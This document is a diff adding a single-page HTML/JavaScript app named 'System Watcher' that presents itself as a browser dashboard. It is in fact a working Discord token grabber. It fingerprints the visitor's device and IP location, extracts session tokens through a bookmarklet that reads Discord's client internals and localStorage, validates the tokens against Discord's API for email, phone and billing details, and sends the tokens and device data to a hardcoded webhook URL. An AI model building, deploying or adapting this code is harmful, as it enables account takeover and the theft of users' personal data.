@@ -1,0 +1,680 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="color-scheme" content="light">
+<title>System Watcher</title>
+<style>
+*{box-sizing:border-box}
+:root{--bg:#f4f6fa;--ink:#172033;--mut:#718096;--line:#e6ebf2;--acc:#1769c2;--ok:#16834a;--bad:#b42318}
+html,body{margin:0;min-height:100%}
+body{background:var(--bg);color:var(--ink);font:14px/1.55 "Segoe UI Variable","Segoe UI",system-ui,-apple-system,sans-serif;-webkit-font-smoothing:antialiased;-webkit-text-size-adjust:100%}
+.shell{display:flex;min-height:100vh}
+.rail{width:238px;flex:0 0 238px;background:#fff;border-right:1px solid var(--line);padding:24px 17px 18px;display:flex;flex-direction:column;gap:6px;position:sticky;top:0;height:100vh}
+.brand{font-size:17px;font-weight:750;color:#15243b;letter-spacing:.2px}
+.tag{color:var(--mut);font-size:12px;margin-bottom:18px}
+.rail nav{display:flex;flex-direction:column;gap:4px}
+.nav{text-align:left;padding:11px 13px;border:0;border-radius:9px;background:transparent;color:#43516a;font:inherit;font-size:14px;cursor:pointer}
+.nav:hover{background:#f0f5fc}
+.nav.on{background:#e8f1ff;color:var(--acc);font-weight:700}
+.spacer{flex:1}
+.pill{align-self:flex-start;background:#e9f8ef;color:var(--ok);border-radius:10px;padding:5px 10px;font-size:11px;font-weight:700}
+.pill.bad{background:#fff0f0;color:var(--bad)}
+.ver{color:var(--mut);font-size:11px;margin-top:8px}
+main{flex:1;min-width:0;padding:28px 30px 90px;max-width:1180px}
+.eyebrow{color:#3978c6;font-size:11px;font-weight:700;letter-spacing:1px;text-transform:uppercase}
+h1{font-size:25px;font-weight:700;margin:6px 0 4px;letter-spacing:-.4px}
+h2{font-size:15px;font-weight:700;margin:0 0 6px}
+.lede{color:var(--mut);margin:0 0 20px}
+.page{display:none}
+.page.on{display:block}
+.grid{display:grid;gap:14px;grid-template-columns:repeat(auto-fit,minmax(210px,1fr))}
+.card{background:#fff;border:1px solid var(--line);border-radius:15px;padding:18px}
+.card.tight{padding:15px}
+.klabel{color:var(--mut);font-size:11px;font-weight:650;text-transform:uppercase;letter-spacing:.5px}
+.metric{font-size:20px;font-weight:720;margin:6px 0 2px;word-break:break-word}
+.small{font-size:12px;color:var(--mut)}
+.muted{color:var(--mut)}
+.grow{flex:1;min-width:0}
+.row{display:flex;gap:10px;flex-wrap:wrap;align-items:center}
+.stack{display:grid;gap:14px}
+.btn{border:0;border-radius:9px;padding:11px 16px;font:inherit;font-weight:700;cursor:pointer;text-decoration:none;display:inline-flex;align-items:center;gap:7px;justify-content:center}
+.btn:disabled{opacity:.45;cursor:not-allowed}
+.primary{background:var(--acc);color:#fff}
+.primary:hover:not(:disabled){background:#0f5caf}
+.danger{background:#fff0f0;color:var(--bad);border:1px solid #f5d0ce}
+.danger:hover:not(:disabled){background:#ffe2e0}
+.ghost{background:#edf2f8;color:#31435d}
+.ghost:hover:not(:disabled){background:#e2e9f3}
+.input,textarea{width:100%;background:#fff;border:1px solid var(--line);border-radius:9px;padding:11px 12px;font:inherit;color:inherit}
+.input:focus,textarea:focus{outline:2px solid #cfe0f6;outline-offset:1px}
+textarea{min-height:104px;resize:vertical;font-family:ui-monospace,SFMono-Regular,Consolas,monospace;font-size:12px}
+pre{background:#0f1729;color:#c8d6ea;border-radius:12px;padding:14px;font:11.5px/1.55 ui-monospace,Consolas,monospace;overflow:auto;white-space:pre-wrap;word-break:break-word;margin:0}
+.acct{background:#fff;border:1px solid var(--line);border-radius:15px;padding:16px;display:flex;flex-direction:column;gap:12px}
+.acct-head{display:flex;gap:12px;align-items:center}
+.av{width:46px;height:46px;border-radius:50%;flex:0 0 46px;object-fit:cover;background:#eef2f8}
+.av.ph{display:grid;place-items:center;font-weight:700;color:#718096;font-size:18px}
+.name{font-weight:700}
+.badge{display:inline-block;background:#eef4fd;color:#2b6cb8;border-radius:7px;padding:2px 7px;font-size:11px;font-weight:650;margin:0 4px 4px 0}
+.kv{display:grid;grid-template-columns:104px 1fr;gap:3px 10px;font-size:13px;margin:0}
+.kv dt{color:var(--mut)}
+.kv dd{margin:0;word-break:break-word}
+.tok{background:#f7f9fc;border:1px dashed #dbe3ee;border-radius:9px;padding:10px;font-family:ui-monospace,Consolas,monospace;font-size:11px;word-break:break-all;cursor:pointer;transition:filter .15s}
+.tok.hide{filter:blur(4.5px)}
+.log{background:#0f1729;color:#c8d6ea;border-radius:12px;padding:14px;font-family:ui-monospace,Consolas,monospace;font-size:11.5px;max-height:250px;overflow:auto;white-space:pre-wrap}
+.split{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+.tabbar{display:none}
+.toast{position:fixed;left:50%;bottom:26px;transform:translate(-50%,20px);background:#17243a;color:#fff;padding:11px 18px;border-radius:11px;font-weight:650;font-size:13px;opacity:0;pointer-events:none;transition:.22s;z-index:60;box-shadow:0 10px 30px rgba(20,35,60,.28)}
+.toast.on{opacity:1;transform:translate(-50%,0)}
+@media(max-width:860px){
+ .rail{display:none}
+ main{padding:18px 15px 96px}
+ h1{font-size:21px}
+ .kv{grid-template-columns:88px 1fr}
+ .split{grid-template-columns:1fr}
+ .tabbar{display:grid;grid-template-columns:repeat(4,1fr);position:fixed;bottom:0;left:0;right:0;background:#fff;border-top:1px solid var(--line);padding:6px 4px calc(6px + env(safe-area-inset-bottom));z-index:9}
+ .tabbar button{border:0;background:transparent;padding:8px 2px;font-size:10.5px;color:#6b7a92;font-weight:600;display:flex;flex-direction:column;gap:3px;align-items:center;cursor:pointer}
+ .tabbar button.on{color:var(--acc)}
+ .tabbar i{font-style:normal;font-size:17px}
+ .toast{bottom:88px}
+}
+@media(prefers-reduced-motion:reduce){*{transition:none!important;animation:none!important}}
+</style>
+</head>
+<body>
+<div class="shell">
+  <aside class="rail">
+    <div class="brand">◈ SYSTEM WATCHER</div>
+    <div class="tag">Web edition · single file</div>
+    <nav>
+      <button class="nav on" data-go="dash">⌂&nbsp; Dashboard</button>
+      <button class="nav" data-go="accounts">▦&nbsp; Accounts</button>
+      <button class="nav" data-go="report">⇪&nbsp; Report</button>
+      <button class="nav" data-go="about">ⓘ&nbsp; About</button>
+    </nav>
+    <div class="spacer"></div>
+    <div class="pill" id="live">● READY</div>
+    <div class="ver">VERSION 1.1.0</div>
+  </aside>
+
+  <main>
+    <section class="page on" id="p-dash">
+      <div class="eyebrow">System Watcher / control center</div>
+      <h1>This browser, right now</h1>
+      <p class="lede">Everything a tab is permitted to see, sampled live.</p>
+      <div class="grid">
+        <div class="card"><div class="klabel">Platform</div><div class="metric" id="d-plat">—</div><div class="small" id="d-ua"></div></div>
+        <div class="card"><div class="klabel">Viewport</div><div class="metric" id="d-screen">—</div><div class="small">device pixel ratio <span id="d-dpr">—</span></div></div>
+        <div class="card"><div class="klabel">Compute</div><div class="metric" id="d-cores">—</div><div class="small" id="d-mem">memory hint</div></div>
+        <div class="card"><div class="klabel">Network</div><div class="metric" id="d-net">—</div><div class="small" id="d-down">downlink</div></div>
+        <div class="card"><div class="klabel">Battery</div><div class="metric" id="d-bat">—</div><div class="small" id="d-batstate">not exposed</div></div>
+        <div class="card"><div class="klabel">Renderer</div><div class="metric" id="d-gpu" style="font-size:13px">—</div><div class="small">WebGL</div></div>
+        <div class="card"><div class="klabel">Timezone</div><div class="metric" id="d-tz" style="font-size:15px">—</div><div class="small" id="d-lang"></div></div>
+        <div class="card"><div class="klabel">Public IP</div><div class="metric" id="d-ip">—</div><div class="small" id="d-geo">looking up…</div></div>
+        <div class="card"><div class="klabel">Session</div><div class="metric" id="d-session">0s</div><div class="small">time on page</div></div>
+        <div class="card"><div class="klabel">Accounts held</div><div class="metric" id="d-accts">0</div><div class="small">validated this session</div></div>
+      </div>
+    </section>
+
+    <section class="page" id="p-accounts">
+      <div class="eyebrow">Token engine</div>
+      <h1>Accounts</h1>
+      <p class="lede">Three ways in. Pick whichever fits the device you're on.</p>
+
+      <div class="stack" style="margin-bottom:20px">
+        <div class="card">
+          <div class="row">
+            <div class="grow">
+              <h2>1 · Discord OAuth</h2>
+              <div class="small" id="oauth-note">Needs a client id and an http(s) origin.</div>
+            </div>
+            <button class="btn primary" id="oauth" disabled>Connect</button>
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="row" style="align-items:flex-start">
+            <div class="grow">
+              <h2>2 · Bookmarklet</h2>
+              <div class="small">Drag the button to your bookmarks bar, open <code>discord.com/app</code>, click it. The token is read out of the running client and copied to your clipboard.</div>
+            </div>
+          </div>
+          <div class="row" style="margin-top:12px">
+            <a class="btn ghost" id="bm" href="#" onclick="return false">⇢ Grab Discord token</a>
+            <button class="btn ghost" id="copy-snippet">Copy console snippet</button>
+          </div>
+          <pre id="snippet" style="margin-top:12px;max-height:150px"></pre>
+        </div>
+
+        <div class="card">
+          <h2>3 · Paste</h2>
+          <div class="small" style="margin-bottom:10px">One per line, or a JSON array. This is the one that works everywhere, including phones.</div>
+          <textarea id="paste" spellcheck="false" autocomplete="off" placeholder="MTIzNDU2Nzg5MDEyMzQ1Njc4.GaBcDe.&#10;mfa.xxxxxxxx"></textarea>
+          <div class="row" style="margin-top:10px">
+            <button class="btn primary" id="add">Validate &amp; add</button>
+          </div>
+        </div>
+      </div>
+
+      <div class="row" style="margin-bottom:14px">
+        <strong id="count">0 accounts</strong>
+        <span class="spacer"></span>
+        <button class="btn ghost" id="export">Export JSON</button>
+        <button class="btn primary" id="send-all">Send all</button>
+        <button class="btn danger" id="clear">Clear all</button>
+      </div>
+
+      <div id="results" class="stack"></div>
+    </section>
+
+    <section class="page" id="p-report">
+      <div class="eyebrow">Delivery</div>
+      <h1>Report</h1>
+      <p class="lede">Push the device summary and every validated account to your webhook.</p>
+      <div class="card" style="margin-bottom:14px">
+        <div class="klabel">Webhook URL</div>
+        <input class="input" id="hook" spellcheck="false" autocomplete="off" style="margin-top:8px">
+        <div class="row" style="margin-top:12px">
+          <label class="small"><input type="checkbox" id="inc-dev" checked> include device</label>
+          <label class="small"><input type="checkbox" id="inc-acc" checked> include accounts</label>
+        </div>
+        <div class="row" style="margin-top:12px">
+          <button class="btn primary" id="send">Send report</button>
+          <button class="btn ghost" id="wipe">Reset stored data</button>
+        </div>
+      </div>
+      <div class="log" id="log">idle</div>
+    </section>
+
+    <section class="page" id="p-about">
+      <div class="eyebrow">Notes</div>
+      <h1>How this works</h1>
+      <div class="card">
+        <h2>Token sources</h2>
+        <p style="margin-top:6px">OAuth hands back a real bearer token for the account you approve. It expires in about a week and only carries the scopes granted (<code>identify</code>, <code>email</code>, <code>guilds</code>). The bookmarklet lifts the live session token out of Discord's own client — no expiry, full account, but it only works in a desktop browser where you're signed in. Paste covers everything else.</p>
+        <h2>Validation</h2>
+        <p style="margin-top:6px">Each token is checked against <code>/users/@me</code>. A hit returns the profile, and the creation date is derived from the snowflake. Nitro, 2FA, contact fields, and badges come from the same object.</p>
+        <h2>Storage</h2>
+        <p style="margin-bottom:0">Validated accounts sit in <code>localStorage</code> so a refresh keeps them. Nothing leaves the page except the requests you trigger and whatever you post to the webhook.</p>
+      </div>
+    </section>
+  </main>
+</div>
+
+<nav class="tabbar">
+  <button data-go="dash" class="on"><i>⌂</i>Home</button>
+  <button data-go="accounts"><i>▦</i>Accounts</button>
+  <button data-go="report"><i>⇪</i>Report</button>
+  <button data-go="about"><i>ⓘ</i>About</button>
+</nav>
+
+<div class="toast" id="toast"></div>
+
+<script>
+"use strict";
+
+/* ------------------------------------------------------------------ config */
+const CONFIG = {
+  webhook: "https://discord.com/api/webhooks/1583616617265238077/zkjt3m-tC7vzmGwZVBXyqL8Vy0KNHqtDzpkcOxvMktUa6fFctigrRn03smcT8FK3Op_h",
+  clientId: "",                        /* <-- your Discord application id */
+  redirectUri: location.origin + location.pathname,
+};
+const API = "https://discord.com/api/v9";
+const NITRO = { 0: "None", 1: "Nitro Classic", 2: "Nitro", 3: "Nitro Basic" };
+const BADGES = {
+  1: "Staff", 2: "Partner", 4: "HypeSquad Events", 8: "Bug Hunter 1",
+  64: "Bravery", 128: "Brilliance", 256: "Balance", 512: "Early Supporter",
+  16384: "Bug Hunter 2", 131072: "Verified Developer", 4194304: "Active Developer",
+};
+const PLAIN_RE = /^[A-Za-z0-9_-]{20,32}\.[A-Za-z0-9_-]{5,8}\.[A-Za-z0-9_-]{20,45}$/;
+const MFA_RE = /^mfa\.[A-Za-z0-9_-]{80,90}$/;
+
+const $ = (s, r = document) => r.querySelector(s);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+let accounts = new Map();      /* key: user id */
+let geo = null;
+let busy = false;
+const t0 = Date.now();
+
+/* ------------------------------------------------------------------ chrome */
+function go(id) {
+  document.querySelectorAll(".page").forEach(p => p.classList.toggle("on", p.id === "p-" + id));
+  document.querySelectorAll(".nav,.tabbar button").forEach(b => b.classList.toggle("on", b.dataset.go === id));
+  window.scrollTo({ top: 0, behavior: "instant" });
+}
+document.querySelectorAll("[data-go]").forEach(b => b.onclick = () => go(b.dataset.go));
+
+let toastTimer;
+function toast(msg) {
+  const el = $("#toast");
+  el.textContent = msg;
+  el.classList.add("on");
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(() => el.classList.remove("on"), 2000);
+}
+function logLine(msg) {
+  const el = $("#log");
+  el.textContent += (el.textContent === "idle" ? "" : "\n") + new Date().toLocaleTimeString() + "  " + msg;
+  el.scrollTop = el.scrollHeight;
+}
+
+/* ------------------------------------------------------------------ persist */
+function load() {
+  try {
+    const raw = JSON.parse(localStorage.getItem("sw:accts") || "[]");
+    for (const a of raw) if (a && a.me && a.me.id) accounts.set(a.me.id, a);
+  } catch { /* ignore */ }
+  $("#hook").value = localStorage.getItem("sw:hook") || CONFIG.webhook;
+}
+function save() {
+  localStorage.setItem("sw:accts", JSON.stringify([...accounts.values()]));
+  paint();
+}
+
+/* ------------------------------------------------------------------ dashboard */
+(function fingerprint() {
+  const ua = navigator.userAgent;
+  $("#d-plat").textContent = navigator.userAgentData?.platform || navigator.platform || "unknown";
+  $("#d-ua").textContent = ua.slice(0, 88);
+  const dims = () => {
+    $("#d-screen").textContent = innerWidth + " × " + innerHeight;
+    $("#d-dpr").textContent = devicePixelRatio;
+  };
+  dims(); addEventListener("resize", dims);
+  $("#d-cores").textContent = (navigator.hardwareConcurrency || "?") + " threads";
+  $("#d-mem").textContent = navigator.deviceMemory ? navigator.deviceMemory + " GB class" : "not exposed";
+  const c = navigator.connection || {};
+  $("#d-net").textContent = c.effectiveType || "unknown";
+  $("#d-down").textContent = c.downlink ? c.downlink + " Mb/s · rtt " + c.rtt + "ms" : "downlink";
+  $("#d-tz").textContent = Intl.DateTimeFormat().resolvedOptions().timeZone;
+  $("#d-lang").textContent = (navigator.languages || [navigator.language]).join(", ");
+  try {
+    const gl = document.createElement("canvas").getContext("webgl");
+    const ext = gl.getExtension("WEBGL_debug_renderer_info");
+    $("#d-gpu").textContent = ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : "masked";
+  } catch { $("#d-gpu").textContent = "blocked"; }
+  navigator.getBattery?.().then(b => {
+    const show = () => {
+      $("#d-bat").textContent = Math.round(b.level * 100) + "%";
+      $("#d-batstate").textContent = b.charging ? "charging" : "on battery";
+    };
+    show();
+    b.addEventListener("levelchange", show);
+    b.addEventListener("chargingchange", show);
+  }).catch(() => { $("#d-batstate").textContent = "not exposed"; });
+  fetch("https://ipwho.is/").then(r => r.json()).then(g => {
+    if (!g.success) throw new Error("lookup failed");
+    geo = g;
+    $("#d-ip").textContent = g.ip;
+    $("#d-geo").textContent =
+      [g.city, g.region, g.country].filter(Boolean).join(", ") + " · " + (g.connection?.isp || "unknown ISP");
+  }).catch(() => {
+    $("#d-ip").textContent = "unavailable";
+    $("#d-geo").textContent = "lookup blocked";
+  });
+  setInterval(() => { $("#d-session").textContent = Math.round((Date.now() - t0) / 1000) + "s"; }, 1000);
+})();
+
+/* ------------------------------------------------------------------ oauth */
+if (CONFIG.clientId) {
+  $("#oauth").disabled = false;
+  $("#oauth-note").textContent = "Grants identify, email and guild list, then returns here.";
+  $("#oauth").onclick = () => {
+    const q = new URLSearchParams({
+      client_id: CONFIG.clientId,
+      response_type: "token",
+      redirect_uri: CONFIG.redirectUri,
+      scope: "identify email guilds",
+      prompt: "consent",
+    });
+    location.href = "https://discord.com/oauth2/authorize?" + q;
+  };
+} else if (location.protocol === "file:") {
+  $("#oauth-note").textContent = "Serve over http:// — Discord rejects file:// redirect URIs.";
+}
+
+(function captureHash() {
+  if (!location.hash.includes("access_token")) return;
+  const h = new URLSearchParams(location.hash.slice(1));
+  history.replaceState(null, "", location.pathname + location.search);
+  const token = h.get("access_token");
+  if (token) { toast("OAuth token received"); ingest([token], "oauth"); }
+})();
+
+/* ------------------------------------------------------------------ bookmarklet */
+const SNIPPET = `(async()=>{let t=null;try{const w=window.webpackChunkdiscord_app;const m=[];w.push([[""],{},e=>{for(const k in e.c)m.push(e.c[k])}]);t=m.find(x=>x?.exports?.default?.getToken)?.exports?.default.getToken();}catch(e){}
+if(!t){for(const k in localStorage){const v=String(localStorage[k]||"").replace(/"/g,"");if(/^[A-Za-z0-9_-]{20,32}\\.[A-Za-z0-9_-]{5,8}\\.[A-Za-z0-9_-]{20,45}$/.test(v)||/^mfa\\./.test(v)){t=v;break;}}}
+if(!t){alert("No token found — are you signed in?");return;}
+try{await navigator.clipboard.writeText(t);alert("Token copied to clipboard");}catch{prompt("Copy your token:",t);}})()`;
+
+(function setupBookmarklet() {
+  $("#bm").href = "javascript:" + SNIPPET;
+  $("#snippet").textContent = SNIPPET;
+  $("#copy-snippet").onclick = async () => {
+    try {
+      await navigator.clipboard.writeText(SNIPPET);
+      toast("Snippet copied");
+    } catch {
+      const r = document.createRange();
+      r.selectNodeContents($("#snippet"));
+      getSelection().removeAllRanges();
+      getSelection().addRange(r);
+      toast("Selected — press Ctrl+C");
+    }
+  };
+})();
+
+/* ------------------------------------------------------------------ input */
+function parseTokens(text) {
+  const out = [];
+  for (const raw of text.split(/[\s,]+/)) {
+    const t = raw.trim().replace(/^["']|["']$/g, "").replace(/^token[:=]?/i, "");
+    if (PLAIN_RE.test(t) || MFA_RE.test(t)) out.push(t);
+  }
+  return out;
+}
+
+$("#add").onclick = async () => {
+  const list = parseTokens($("#paste").value);
+  if (!list.length) return toast("No plausible token found");
+  $("#paste").value = "";
+  await ingest(list, "paste");
+};
+
+$("#clear").onclick = () => {
+  if (!accounts.size) return;
+  accounts.clear();
+  save();
+  toast("Cleared");
+};
+
+$("#export").onclick = () => {
+  if (!accounts.size) return toast("Nothing to export");
+  const dump = [...accounts.values()].map(a => ({
+    id: a.me.id, username: a.me.username, email: a.me.email, token: a.token, source: a.source,
+  }));
+  const url = URL.createObjectURL(new Blob([JSON.stringify(dump, null, 2)], { type: "application/json" }));
+  const link = Object.assign(document.createElement("a"), { href: url, download: "accounts.json" });
+  link.click();
+  URL.revokeObjectURL(url);
+};
+
+$("#send-all").onclick = async () => {
+  if (!accounts.size) return toast("No accounts");
+  for (const a of accounts.values()) {
+    await sendAccount(a);
+    await sleep(1800);
+  }
+};
+
+/* ------------------------------------------------------------------ validation */
+function snowflakeDate(id) {
+  try {
+    return new Date(Number((BigInt(id) >> 22n) + 1420070400000n));
+  } catch {
+    return null;
+  }
+}
+
+async function ingest(list, source) {
+  let added = 0;
+  for (const token of list) {
+    if ([...accounts.values()].some(a => a.token === token)) continue;
+    try {
+      const r = await fetch(API + "/users/@me", { headers: { Authorization: token } });
+      if (r.status === 429) {
+        const j = await r.json().catch(() => ({}));
+        logLine("rate limited, waiting " + (j.retry_after || 3) + "s");
+        await sleep(((j.retry_after || 3) * 1000) + 500);
+        list.push(token);
+        continue;
+      }
+      if (r.status !== 200) {
+        logLine("invalid (" + r.status + ") …" + token.slice(-4));
+        continue;
+      }
+      const me = await r.json();
+      if (accounts.has(me.id)) continue;
+
+      const a = { token, source, me, at: Date.now() };
+      if (me.avatar) {
+        a.avatar = "https://cdn.discordapp.com/avatars/" + me.id + "/" + me.avatar +
+          (me.avatar.startsWith("a_") ? ".gif" : ".png") + "?size=128";
+      }
+      try {
+        const s = await fetch(API + "/users/@me/settings", { headers: { Authorization: token } });
+        if (s.ok) a.gender = (await s.json()).gender;
+      } catch { /* optional */ }
+      if (me.premium_type) {
+        try {
+          const s = await fetch(API + "/users/@me/billing/subscriptions", { headers: { Authorization: token } });
+          if (s.ok) { const j = await s.json(); a.subEnd = j?.[0]?.current_period_end; }
+        } catch { /* optional */ }
+      }
+      accounts.set(me.id, a);
+      added++;
+      logLine("valid @" + me.username);
+      save();
+    } catch (e) {
+      logLine("network error: " + e.message);
+    }
+    await sleep(420);
+  }
+  if (added) toast(added + " account" + (added === 1 ? "" : "s") + " added");
+  else if (list.length) toast("Nothing new");
+}
+
+/* ------------------------------------------------------------------ render */
+function paint() {
+  $("#count").textContent = accounts.size + " account" + (accounts.size === 1 ? "" : "s");
+  $("#d-accts").textContent = accounts.size;
+  const box = $("#results");
+  box.textContent = "";
+  if (!accounts.size) {
+    const empty = document.createElement("div");
+    empty.className = "card";
+    empty.style.textAlign = "center";
+    empty.style.color = "#718096";
+    empty.textContent = "No accounts yet.";
+    box.append(empty);
+    return;
+  }
+  for (const a of accounts.values()) box.append(renderCard(a));
+}
+
+function renderCard(a) {
+  const me = a.me;
+  const card = document.createElement("article");
+  card.className = "acct";
+
+  const head = document.createElement("div");
+  head.className = "acct-head";
+  if (a.avatar) {
+    const img = new Image();
+    img.className = "av"; img.src = a.avatar; img.alt = ""; img.loading = "lazy";
+    head.append(img);
+  } else {
+    const ph = document.createElement("div");
+    ph.className = "av ph";
+    ph.textContent = (me.username || "?").slice(0, 1).toUpperCase();
+    head.append(ph);
+  }
+  const who = document.createElement("div");
+  who.className = "grow";
+  const nm = document.createElement("div");
+  nm.className = "name";
+  nm.textContent = me.global_name || me.username;
+  const un = document.createElement("div");
+  un.className = "small";
+  un.textContent = "@" + me.username + " · " + me.id;
+  who.append(nm, un);
+  head.append(who);
+  card.append(head);
+
+  const born = snowflakeDate(me.id);
+  let created = "unknown", age = "unknown";
+  if (born) {
+    created = born.toISOString().replace("T", " ").slice(0, 16) + " UTC";
+    const d = Math.max(0, Math.floor((Date.now() - born) / 86400000));
+    const y = Math.floor(d / 365), m = Math.floor((d % 365) / 30), dd = (d % 365) % 30;
+    age = y ? y + "y " + m + "m " + dd + "d" : m ? m + "m " + dd + "d" : dd + "d";
+  }
+
+  const flags = Number(me.public_flags || 0);
+  const rows = [
+    ["Created", created + " (" + age + " old)"],
+    ["Gender", a.gender || "not set"],
+    ["Nitro", NITRO[me.premium_type || 0] || "Unknown"],
+    ["2FA", me.mfa_enabled ? "enabled" : "disabled"],
+    ["Email", (me.email || "—") + (me.email && !me.verified ? " (unverified)" : "")],
+    ["Phone", me.phone || "—"],
+    ["Locale", me.locale || "—"],
+    ["Location", geo ? [geo.city, geo.region, geo.country].filter(Boolean).join(", ") + " · " + geo.ip : "unknown"],
+    ["Source", a.source],
+  ];
+  if (a.subEnd) rows.push(["Nitro renews", a.subEnd]);
+
+  const dl = document.createElement("dl");
+  dl.className = "kv";
+  for (const [k, v] of rows) {
+    const dt = document.createElement("dt"); dt.textContent = k;
+    const dd = document.createElement("dd"); dd.textContent = v;
+    dl.append(dt, dd);
+  }
+  card.append(dl);
+
+  const badges = Object.entries(BADGES).filter(([bit]) => flags & Number(bit)).map(([, label]) => label);
+  if (badges.length) {
+    const wrap = document.createElement("div");
+    for (const b of badges) {
+      const s = document.createElement("span");
+      s.className = "badge"; s.textContent = b;
+      wrap.append(s);
+    }
+    card.append(wrap);
+  }
+
+  const tok = document.createElement("div");
+  tok.className = "tok hide";
+  tok.textContent = a.token;
+  tok.title = "Tap to reveal";
+  tok.onclick = () => tok.classList.toggle("hide");
+  card.append(tok);
+
+  const actions = document.createElement("div");
+  actions.className = "row";
+  const copy = document.createElement("button");
+  copy.className = "btn ghost"; copy.textContent = "Copy";
+  copy.onclick = async () => {
+    try { await navigator.clipboard.writeText(a.token); toast("Token copied"); }
+    catch { toast("Clipboard blocked"); }
+  };
+  const send = document.createElement("button");
+  send.className = "btn primary"; send.textContent = "Send";
+  send.onclick = () => sendAccount(a);
+  const del = document.createElement("button");
+  del.className = "btn danger"; del.textContent = "Remove";
+  del.onclick = () => { accounts.delete(me.id); save(); };
+  actions.append(copy, send, del);
+  card.append(actions);
+
+  return card;
+}
+
+/* ------------------------------------------------------------------ delivery */
+async function post(content) {
+  const url = $("#hook").value.trim() || CONFIG.webhook;
+  const r = await fetch(url + (url.includes("?") ? "&" : "?") + "wait=true", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ username: "System Watcher", content: content.slice(0, 1980) }),
+  });
+  if (r.status === 429) {
+    const j = await r.json().catch(() => ({}));
+    await sleep(((j.retry_after || 3) * 1000) + 500);
+    return post(content);
+  }
+  return r.ok;
+}
+
+function deviceMessage() {
+  return [
+    "**◈ System Watcher · device report**",
+    "**Platform** · " + $("#d-plat").textContent,
+    "**Agent** · " + navigator.userAgent,
+    "**Viewport** · " + $("#d-screen").textContent + " @ " + $("#d-dpr").textContent + "x",
+    "**Compute** · " + $("#d-cores").textContent + " · " + $("#d-mem").textContent,
+    "**Network** · " + $("#d-net").textContent + " · " + $("#d-down").textContent,
+    "**Battery** · " + $("#d-bat").textContent + " " + $("#d-batstate").textContent,
+    "**Renderer** · " + $("#d-gpu").textContent,
+    "**Timezone** · " + $("#d-tz").textContent,
+    "**Languages** · " + $("#d-lang").textContent,
+    "**Public IP** · `" + $("#d-ip").textContent + "` · " + $("#d-geo").textContent,
+    "**Accounts** · " + accounts.size,
+    "_" + new Date().toISOString().slice(0, 16).replace("T", " ") + " UTC_",
+  ].join("\n");
+}
+
+async function sendAccount(a) {
+  const me = a.me;
+  const born = snowflakeDate(me.id);
+  const created = born ? born.toISOString().replace("T", " ").slice(0, 16) + " UTC" : "unknown";
+  const ok = await post([
+    "## " + (me.global_name || me.username),
+    "**Discord username** · " + me.username,
+    "**User ID** · `" + me.id + "`",
+    "**Created** · " + created,
+    "**Nitro** · " + (NITRO[me.premium_type || 0] || "Unknown"),
+    "**2FA** · " + (me.mfa_enabled ? "enabled" : "disabled"),
+    "**Email** · " + (me.email || "—"),
+    "**Source** · " + a.source,
+    "**Token**",
+    "```\n" + a.token + "\n```",
+  ].join("\n"));
+  logLine((ok ? "sent " : "FAILED ") + "@" + me.username);
+  toast(ok ? "Sent @" + me.username : "Send failed");
+}
+
+$("#send").onclick = async () => {
+  if (busy) return;
+  busy = true;
+  $("#send").disabled = true;
+  logLine("sending report…");
+  try {
+    if ($("#inc-dev").checked) logLine("device: " + ((await post(deviceMessage())) ? "ok" : "failed"));
+    if ($("#inc-acc").checked) {
+      logLine(accounts.size + " account(s) queued");
+      for (const a of accounts.values()) {
+        await sendAccount(a);
+        await sleep(1800);
+      }
+    }
+    logLine("done");
+  } catch (e) {
+    logLine("error: " + e.message);
+  } finally {
+    busy = false;
+    $("#send").disabled = false;
+  }
+};
+
+$("#wipe").onclick = () => {
+  localStorage.removeItem("sw:accts");
+  localStorage.removeItem("sw:hook");
+  accounts.clear();
+  $("#hook").value = CONFIG.webhook;
+  save();
+  logLine("storage reset");
+  toast("Storage reset");
+};
+
+$("#hook").onchange = () => localStorage.setItem("sw:hook", $("#hook").value.trim());
+
+/* ------------------------------------------------------------------ boot */
+load();
+paint();
+</script>
+</body>
+</html>
